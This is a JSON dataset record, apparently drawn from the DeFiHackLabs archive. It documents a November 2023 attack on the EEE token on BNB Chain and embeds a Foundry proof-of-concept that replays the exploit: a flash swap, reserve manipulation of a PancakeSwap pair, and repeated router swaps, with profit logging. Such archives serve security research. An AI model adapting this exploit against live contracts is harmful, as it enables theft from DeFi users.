@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20231101_eee",
+  "slug": "eee_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "EEE",
+  "attack_date": "2023-11-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x0506e571aba3dd4c9d71bed479a4e6d40d95c833#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\n// @KeyInfo - Total Lost : ~$22.8K\n// Attacker : https://bscscan.com/address/0xb06d402705ad5156b42e4279903cbd7771cf59c9\n// Attack Contract : https://bscscan.com/address/0x9a16b5375e79e409a8bfdb17cfe568e533c2d7c5\n// Vulnerable Contract : https://bscscan.com/address/0x0506e571aba3dd4c9d71bed479a4e6d40d95c833\n// Attack Tx : https://bscscan.com/tx/0x7312d9f9c13fc69f00f58e92a112a3e7f036ced7e65f7e0fa67382488d5557dc\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x0506e571aba3dd4c9d71bed479a4e6d40d95c833#code\n\n// @Analysis\n// Post-mortem :\n// Twitter Guy :\n// Hacking God :\n\n// @Other Findings\n// address 0xde19b6f4eaaf3a897d1b190d37c86d6ef3b24d02 gained 9,358,702 EEE Token\n// address 0xe568a4ce2eb77d230e1473d2cfd5b5e2129f69a8 gained 18K USD\n// address 0xfef7b2b4fd8f9fdca24713999a5e76c044ccfc0d gained 27K USD\n\npragma solidity ^0.8.0;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IPancakePool {\n    function swap(uint256, uint256, address, bytes calldata) external;\n}\n\ninterface IAttackRouter {\n    function swap(address, uint256) external;\n}\n\ncontract ContractTest is Test {\n    IPancakePool pancake = IPancakePool(0xa75C7EeF342Fc4c024253AA912f92c8F4C0401b0);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    address usdtAddress = 0x55d398326f99059fF775485246999027B3197955;\n    IERC20 usdt = IERC20(payable(usdtAddress));\n    IPancakePair pair = IPancakePair(0x5813d7818c9d8F29A9a96B00031ef576E892DEf4);\n    IPancakeRouter router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n\n    address cake_LP = 0x0506e571ABa3dD4C9d71bEd479A4e6d40d95C833;\n    address EEE = 0x297f3996Ce5C2Dcd033c77098ca9e1acc3c3C3Ee;\n    address swap_router = 0x5002F2D9Ac1763F9cF02551B3A72a42E792AE9Ea;\n\n    function setUp() external {\n        cheats.createSelectFork(\"bsc\", 33_940_984 - 1);\n    }\n\n    function testExploit() external {\n        uint256 before = usdt.balanceOf(address(this));\n        emit log_named_uint(\"[Begin] Attacker USDT before exploit\", before);\n        address me = address(this);\n        pancake.swap(750_000_000_000_000_000_000_000, 0, me, \"0x00\");\n        uint256 after_attack = usdt.balanceOf(address(this));\n        emit log_named_uint(\"[End] Attacker USDT after exploit\", after_attack);\n        emit log_named_uint(\"[End] Profit in $\", (after_attack - before) / 1e18);\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        usdt.transfer(cake_LP, amount0); // transfer usdt to the LP, surging the usdt supply\n\n        uint256 EEE_amount = 52_000_000_000_000_000_000_000_000;\n        IPancakePool(cake_LP).swap(EEE_amount, 0, address(this), \"\"); // get EEE\n        IERC20(EEE).approve(swap_router, 100_000_000_000_000_000_000_000_000_000_000);\n\n        // swap EEE to USDT\n        IAttackRouter(swap_router).swap(EEE, 3_000_000_000_000_000_000_000_000);\n        uint8 index = 0;\n        while (index < 8) {\n            IAttackRouter(swap_router).swap(EEE, 800_000_000_000_000_000_000_000);\n            index++;\n        }\n\n        IERC20(EEE).transfer(cake_LP, IERC20(EEE).balanceOf(address(this))); // transfer directly to the LP\n\n        IPancakePool(cake_LP).swap(0, 188_300_000_000_000_000_000_000, address(this), \"\"); // swap EEE to USDT\n        usdt.transfer(0xa75C7EeF342Fc4c024253AA912f92c8F4C0401b0, 751_950_000_000_000_000_000_000); // payback\n    }\n\n    fallback() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-11/EEE_exp.sol",
+    "is_unlisted": true
+  }
+}
